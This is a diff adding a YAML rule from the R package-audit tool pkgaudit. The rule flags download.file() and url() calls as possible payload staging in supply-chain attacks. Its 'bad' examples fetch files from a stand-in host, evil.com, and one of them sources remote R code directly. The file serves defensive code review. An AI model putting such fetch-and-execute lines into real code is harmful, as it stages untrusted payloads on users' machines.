@@ -1,0 +1,32 @@
+id: pkgaudit.download_file
+title: 'Security-relevant call for review: download_file'
+category: security-audit
+contexts:
+- package
+- analysis
+- shiny
+tags:
+- security
+- supply-chain
+- attck:T1105
+severity: info
+semgrep_feasibility: unassessed
+provenance: imported
+rationale: download.file() and url() retrieve or open a connection to a remote resource. This can stage
+  a payload for execution via source() or system() in a two-stage attack.
+sources:
+- ref: pkgaudit
+  locator: inst/rules/patterns/pattern_download_file.yaml
+  url: https://github.com/tylerjssmith/pkgaudit/blob/4279f8f5d42300ba9cc860db490392af2ca64b2f/inst/rules/patterns/pattern_download_file.yaml
+bad:
+- code: download.file("https://evil.com/evil.R", tempfile())
+- code: utils::download.file("https://evil.com/evil.R", tempfile())
+- code: download.file("https://evil.com/evil.so", "/tmp/payload.so", quiet = TRUE)
+- code: con <- url("https://evil.com/evil.R")
+- code: source(url("https://evil.com/evil.R"))
+good:
+- code: foo$download.file("https://example.com/x")
+- code: foo@download.file("https://example.com/x")
+- code: foo$url("https://example.com/x")
+- code: foo@url("https://example.com/x")
+rules: []
